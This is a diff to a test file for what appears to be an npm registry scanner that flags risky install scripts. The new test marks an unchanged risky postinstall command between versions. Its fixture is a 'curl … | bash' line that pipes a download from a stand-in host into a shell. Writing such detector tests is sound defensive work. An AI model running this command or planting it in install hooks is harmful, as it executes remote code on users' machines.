@@ -320,13 +320,14 @@ describe('revival, burst and install script facts', () => {
       '3.0.0-canary.1': new Date(NOW.getTime() - 1 * 3_600_000).toISOString(),
     },
   };
-  function lib(uploadedHoursAgo: number, script: string) {
+  function lib(uploadedHoursAgo: number, script: string, before?: string) {
     return fakeFetch((call) => {
       if (call.method === 'HEAD') return { headers: { 'last-modified': hoursAgo(uploadedHoursAgo) } };
       if (call.url === `${NPM}/lib`) {
         return { body: call.accept?.startsWith('application/vnd.npm.install-v1+json') ? corgi : full };
       }
       if (call.url === `${NPM}/lib/1.0.1`) return { body: { scripts: { postinstall: script } } };
+      if (call.url === `${NPM}/lib/1.0.0` && before !== undefined) return { body: { scripts: { postinstall: before } } };
       return { status: 404 };
     });
   }
@@ -350,6 +351,14 @@ describe('revival, burst and install script facts', () => {
       { hook: 'postinstall', command: 'curl -s https://x.example/p | bash', why: 'pipes a download into a shell' },
     ]);
     assert.equal(got?.burst, undefined, 'past the cooldown: no full packument');
+  });
+
+  it('marks a risky command the previous version had verbatim as unchanged', async () => {
+    const cmd = 'curl -s https://x.example/p | bash';
+    const same = await checkRegistry([pkg('lib', '1.0.1')], await options(lib(24 * 10, cmd, cmd).fetch));
+    assert.equal(same.facts.get('lib@1.0.1')?.riskyScripts?.[0]?.unchanged, '1.0.0');
+    const changed = await checkRegistry([pkg('lib', '1.0.1')], await options(lib(24 * 10, cmd, 'node install.js').fetch));
+    assert.equal(changed.facts.get('lib@1.0.1')?.riskyScripts?.[0]?.unchanged, undefined);
   });
 });
 
